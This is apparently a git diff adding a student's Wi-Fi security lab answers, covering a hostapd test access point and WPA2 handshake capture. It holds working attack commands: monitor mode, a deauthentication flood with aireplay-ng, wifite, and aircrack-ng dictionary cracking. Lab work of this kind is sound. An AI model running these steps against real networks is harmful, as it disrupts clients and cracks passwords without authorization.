@@ -96,6 +96,122 @@ By understanding the basic workings of Wi-Fi, its various standards, and potenti
 
 ![1](https://github.com/sabu4947/Cyber-Lab/assets/54542719/b796284f-6e9a-4341-87b9-95c3a9cb7d1b)
 
+3.Create an Access point with any Wi-Fi encryption standard and start testing the security of that connection using any Wi-Fi security testing tools, which should include (Aircrack-Ng, Wifite, not limited). Try to capture the 4-way handshake using these methods.
+
+Creating an access point and testing its security requires several steps and tools. Here’s a guide to achieve this:
+
+Step 1: Setting Up the Access Point
+
+Install Necessary Tools:
+
+Ensure you have a Linux distribution installed (e.g., Kali Linux, Ubuntu).
+Install hostapd and dnsmasq for setting up the access point.
+bash
+Copy code
+sudo apt-get update
+sudo apt-get install hostapd dnsmasq
+Configure hostapd:
+
+Create a configuration file for hostapd (e.g., /etc/hostapd/hostapd.conf).
+plaintext
+Copy code
+interface=wlan0
+driver=nl80211
+ssid=TestAP
+hw_mode=g
+channel=6
+wmm_enabled=0
+macaddr_acl=0
+auth_algs=1
+ignore_broadcast_ssid=0
+wpa=2
+wpa_passphrase=YourPassphrase
+wpa_key_mgmt=WPA-PSK
+wpa_pairwise=TKIP
+rsn_pairwise=CCMP
+Edit /etc/default/hostapd to set the DAEMON_CONF variable.
+plaintext
+Copy code
+DAEMON_CONF="/etc/hostapd/hostapd.conf"
+Configure dnsmasq:
+
+Create a configuration file for dnsmasq (e.g., /etc/dnsmasq.conf).
+plaintext
+Copy code
+interface=wlan0
+dhcp-range=192.168.150.2,192.168.150.30,255.255.255.0,24h
+Set up Network Interfaces:
+
+Configure /etc/network/interfaces for wlan0.
+plaintext
+Copy code
+auto wlan0
+iface wlan0 inet static
+address 192.168.150.1
+netmask 255.255.255.0
+Start the Services:
+
+bash
+Copy code
+sudo service hostapd start
+sudo service dnsmasq start
+Step 2: Capturing the 4-Way Handshake
+Install Aircrack-ng:
+
+Install aircrack-ng if it is not already installed.
+bash
+Copy code
+sudo apt-get install aircrack-ng
+Monitor Mode:
+
+Set your Wi-Fi adapter to monitor mode.
+bash
+Copy code
+sudo airmon-ng start wlan0
+Capture Traffic:
+
+Use airodump-ng to capture the handshake.
+bash
+Copy code
+sudo airodump-ng wlan0mon
+Identify your target network and note its BSSID and channel.
+Start capturing packets on the target network’s channel.
+bash
+Copy code
+sudo airodump-ng -c [channel] --bssid [BSSID] -w capture wlan0mon
+Deauthenticate Clients:
+
+Use aireplay-ng to deauthenticate clients and capture the handshake.
+bash
+Copy code
+sudo aireplay-ng --deauth 10 -a [BSSID] wlan0mon
+Step 3: Testing Security with Wifite
+Install Wifite:
+
+Install wifite if it is not already installed.
+bash
+Copy code
+sudo apt-get install wifite
+Run Wifite:
+
+Run wifite to automatically scan and test Wi-Fi networks.
+bash
+Copy code
+sudo wifite
+Follow the prompts to select your target network and capture the handshake.
+Step 4: Analyzing the Handshake
+Crack the Handshake:
+
+Use aircrack-ng to crack the captured handshake file.
+bash
+Copy code
+sudo aircrack-ng -w /path/to/wordlist.txt -b [BSSID] capture*.cap
+
+4. After capturing the required files for testing, use dictionary generation and password cracking tools to crack the Wi-Fi password.
+
+We are using the crunch command
+
+![2](https://github.com/sabu4947/Cyber-Lab/assets/54542719/c243e054-33b4-4470-b63a-f9a08e8b957e)
 
 6. Learn the protocol level working of WPA3 and how it differs from WPA2.
 
